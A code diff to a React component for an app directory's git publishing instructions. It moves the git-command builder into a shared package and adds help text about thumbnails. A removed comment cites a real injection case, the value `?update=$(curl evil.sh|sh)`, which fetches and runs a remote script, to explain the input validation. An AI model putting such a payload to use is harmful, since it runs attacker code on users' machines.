@@ -1,3 +1,4 @@
+import { gitCommands } from '@softn/bundle-format/publish';
 import React, { useId, useState } from 'react';
 import { ApiError } from '../../lib/api';
 import type { KeyImportResult, KeyStoreResult } from '../../lib/keyStore';
@@ -79,38 +80,7 @@ export function KeyBackupDownload({ label = 'Download backup' }: { label?: strin
   );
 }
 
-/**
- * The commands that make a project's git repository publish to this app. The app's name is the username in the
- * address, which is what makes git's credential helpers keep this app's key apart from another's. The key itself never
- * goes in the address: that would put it in the repository's config, in plain text. `http.postBuffer` makes git send a
- * large push with its length: sent in chunks, PHP behind Apache's FastCGI or CGI receives none of it.
- *
- * The remote's own push refspec makes a plain `git push softn` publish the commit checked out, from any branch. Without
- * it git answers that with `git push --set-upstream softn main`, and a branch that follows that pulls from the directory
- * from then on, which serves no fetches: every `git pull` fails, a project's own remote set aside. `skipFetchAll` leaves
- * it out of `git fetch --all` and `git remote update`.
- *
- * `git remote add` also writes a fetch refspec, which the directory has no use for and which did harm: with it, each
- * push leaves `refs/remotes/softn/main` behind, and `git push --force-with-lease softn` compares that with what the
- * directory offers, which is nothing, and refuses every push after the first as "stale info". The second line takes the
- * refspec away. Every line runs as it is in Command Prompt, PowerShell and a POSIX shell.
- *
- * These get pasted into a shell, so nothing goes in but what the directory itself allows as a name (Catalog::validSlug),
- * and anything else gives no commands. The directory answers loose spellings of a name, so a value from an address is
- * not one: `?update=$(curl evil.sh|sh)` opened a real app's page and put that in the commands.
- */
-export function gitCommands(slug: string, origin: string): string {
-  if (!/^[a-z0-9][a-z0-9-]{0,63}$/.test(slug)) return '';
-  const site = new URL(origin);
-  return [
-    `git remote add softn ${site.protocol}//${slug}@${site.host}/api/git/${slug}.git`,
-    'git config --unset remote.softn.fetch',
-    'git config remote.softn.push HEAD:refs/heads/main',
-    'git config remote.softn.skipFetchAll true',
-    'git config http.postBuffer 64M',
-    'git push softn',
-  ].join('\n');
-}
+export { gitCommands };
 
 /** Publishing the next versions of an app from a git repository, with its edit key as the password. */
 export function PushWithGit({ slug }: { slug: string }): React.ReactElement | null {
@@ -125,6 +95,11 @@ export function PushWithGit({ slug }: { slug: string }): React.ReactElement | nu
         <code>git push softn</code> publishes the commit you are on, from any branch. When git asks for a password, give it
         the edit key. Where git keeps passwords, it keeps this app’s under the app’s name. A push of the files the latest
         version already has publishes nothing new.
+      </p>
+      <p className="muted">
+        To update the directory thumbnail with a push, commit a PNG, JPEG, WebP or GIF and set{' '}
+        <code>{'"thumbnail": "assets/cover.png"'}</code> in <code>manifest.json</code> to its path from the root.
+        Omit the field to keep the current picture.
       </p>
       <pre className="source-code">
         <code>{commands}</code>
